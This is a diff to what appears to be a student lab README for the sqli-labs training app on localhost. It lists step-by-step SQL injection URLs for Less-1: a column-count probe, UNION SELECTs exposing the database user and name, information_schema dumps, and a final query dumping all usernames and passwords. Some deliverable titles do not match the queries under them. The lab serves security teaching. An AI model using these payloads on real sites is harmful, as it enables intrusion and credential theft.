@@ -54,3 +54,20 @@ sudo nano index.php
 ```
 * Add the following lines:
 <img width="845" alt="Deliverable 0" src="https://user-images.githubusercontent.com/60114072/200614630-c1178f80-35e6-46ef-bffd-bf95f6a97a4b.png">
+
+* Go through the following [SQLi walk through](https://dinohacks.blogspot.com/2019/09/audi-sqli-labs-lesson-1-walkthrough.html)
+* Capture and label screenshots for:
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/``` in search bar
+
+### Deliverable 1. Display the Login name and password for arbitrary user
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=1``` in search bar
+### Deliverable 2. Error condition when number of columns are exceeded
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=1' order by 4%20--+``` in search bar
+### Deliverable 3. A Union select that displays your own value for login name and password
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=-1' union select 1,user(),database()%20--+``` in search bar
+### Deliverable 4. Another union that displays the mysql user and database
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database()--+``` in search bar
+### Deliverable 5. A union that dumps all the tables in the current database
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database()--+``` in search bar
+### Deliverable 6. A union that dumps all the usernames and passwords
+* Open chrome, enter ```localhost/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(username),group_concat(password) from users --+```
